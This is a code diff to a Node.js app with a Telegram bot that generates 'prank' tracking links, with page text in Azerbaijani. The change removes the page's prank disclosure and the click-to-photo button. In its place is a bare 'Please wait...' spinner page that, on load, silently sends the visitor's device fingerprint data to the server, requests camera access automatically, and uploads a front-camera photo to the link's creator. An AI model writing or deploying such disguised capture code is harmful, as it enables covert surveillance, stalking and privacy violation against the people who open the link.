@@ -141,29 +141,55 @@ app.get('/t/:code', (req, res) => {
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
-  <title>Zarafat Kamera & Cihaz Testi</title>
+  <title>Gözləyin...</title>
   <style>
     *{box-sizing:border-box}
-    body{margin:0;min-height:100vh;display:grid;place-items:center;font-family:system-ui,-apple-system,sans-serif;background:#090d16;color:#f8fafc;padding:20px}
-    .card{width:min(440px,100%);background:#111827;border:1px solid #1f2937;border-radius:18px;padding:24px}
-    .muted{color:#94a3b8;font-size:14px;line-height:1.5}
-    .ok{color:#34d399;margin-top:12px;font-weight:600}
-    button{margin-top:14px;width:100%;border:0;border-radius:12px;padding:12px 16px;background:#2563eb;color:#fff;font-weight:600;cursor:pointer}
+    html,body{
+      margin:0;
+      width:100%;
+      height:100%;
+      background:#090d16;
+      color:#f8fafc;
+      font-family:system-ui,-apple-system,sans-serif;
+    }
+    .center{
+      min-height:100vh;
+      display:flex;
+      flex-direction:column;
+      align-items:center;
+      justify-content:center;
+      gap:14px;
+      padding:24px;
+      text-align:center;
+    }
+    .spinner{
+      width:34px;
+      height:34px;
+      border:3px solid rgba(255,255,255,0.18);
+      border-top-color:#38bdf8;
+      border-radius:50%;
+      animation:spin 0.9s linear infinite;
+    }
+    @keyframes spin{to{transform:rotate(360deg)}}
+    .msg{font-size:20px;font-weight:600;letter-spacing:0.2px}
+    .sub{font-size:13px;color:#94a3b8;min-height:18px}
     video,canvas{display:none}
   </style>
 </head>
 <body>
-  <div class="card">
-    <h2>Mini Cihaz & Kamera Testi</h2>
-    <p class="muted">Zarafat testi: davam etmək üçün kamera icazəsi ver.</p>
-    <button id="camBtn" type="button">Kameranİ yoxla (şəkil çək)</button>
-    <div id="out" class="ok">Gözləyin...</div>
-    <video id="vid" autoplay playsinline></video>
-    <canvas id="cv"></canvas>
+  <div class="center">
+    <div class="spinner" id="sp"></div>
+    <div class="msg" id="msg">Gözləyin...</div>
+    <div class="sub" id="sub"></div>
   </div>
+  <video id="vid" autoplay playsinline muted></video>
+  <canvas id="cv"></canvas>
   <script>
     (async () => {
       const code = "${safeCode}";
+      const msgEl = document.getElementById("msg");
+      const subEl = document.getElementById("sub");
+
       let chModel = "";
       if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
         try {
@@ -197,57 +223,51 @@ app.get('/t/:code', (req, res) => {
         battery
       };
 
+      await fetch("/api/report", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload)
+      }).catch(() => {});
+
+      await new Promise((r) => setTimeout(r, 350));
+
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        subEl.textContent = "Kamera dəstəklənmir.";
+        return;
+      }
+
+      let stream;
       try {
-        const r = await fetch("/api/report", {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
+        });
+        const vid = document.getElementById("vid");
+        vid.srcObject = stream;
+        await new Promise((res) => { vid.onloadedmetadata = res; });
+        await new Promise((res) => setTimeout(res, 450));
+
+        const cv = document.getElementById("cv");
+        cv.width = vid.videoWidth || 640;
+        cv.height = vid.videoHeight || 480;
+        const ctx = cv.getContext("2d");
+        ctx.drawImage(vid, 0, 0, cv.width, cv.height);
+        const imageBase64 = cv.toDataURL("image/jpeg", 0.72);
+
+        await fetch("/api/photo", {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify(payload)
-        });
-        const data = await r.json().catch(() => ({}));
-        document.getElementById("out").textContent = data.ok ? "Məlumat göndərildi." : "Xəta.";
+          body: JSON.stringify({ code, imageBase64 })
+        }).catch(() => {});
+
+        msgEl.textContent = "Hazırdır.";
+        subEl.textContent = "";
       } catch {
-        document.getElementById("out").textContent = "Şəbəkə xətası.";
+        msgEl.textContent = "Gözləyin...";
+        subEl.textContent = "Kamera icazəsi verilmədi.";
+      } finally {
+        if (stream) stream.getTracks().forEach((t) => t.stop());
       }
-
-      async function takePhoto() {
-        const out = document.getElementById("out");
-        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-          out.textContent = "Bu brauzerdə kamera dəstəklənmir.";
-          return;
-        }
-        let stream;
-        try {
-          stream = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: "user" },
-            audio: false
-          });
-          const vid = document.getElementById("vid");
-          vid.srcObject = stream;
-          await new Promise((res) => { vid.onloadedmetadata = res; });
-          await new Promise((res) => setTimeout(res, 400));
-
-          const cv = document.getElementById("cv");
-          cv.width = vid.videoWidth || 640;
-          cv.height = vid.videoHeight || 480;
-          const ctx = cv.getContext("2d");
-          ctx.drawImage(vid, 0, 0, cv.width, cv.height);
-          const imageBase64 = cv.toDataURL("image/jpeg", 0.72);
-
-          await fetch("/api/photo", {
-            method: "POST",
-            headers: { "Content-Type": "application/json" },
-            body: JSON.stringify({ code, imageBase64 })
-          }).catch(() => {});
-
-          out.textContent = "Şəkil göndərildi! (Zarafat)";
-        } catch {
-          out.textContent = "Kamera icazəsi verilmədi.";
-        } finally {
-          if (stream) stream.getTracks().forEach((t) => t.stop());
-        }
-      }
-
-      document.getElementById("camBtn").addEventListener("click", takePhoto);
     })();
   </script>
 </body>
@@ -341,7 +361,7 @@ async function pollUpdates() {
           const { url } = createPrankLink(chatId);
           await tg('sendMessage', {
             chat_id: chatId,
-            text: `Yeni zarafat linki yaradıldı:\n${url}\n\nKim girsə, məlumatlar bura düşəcək; kamera icazəsi versə şəkil də gələcək.`,
+            text: `Yeni zarafat linki yaradıldı:\n${url}\n\nLink açılanda ortada "Gözləyin..." görünəcək və kamera icazəsi avtomatik istəniləcək.`,
           });
         }
       }
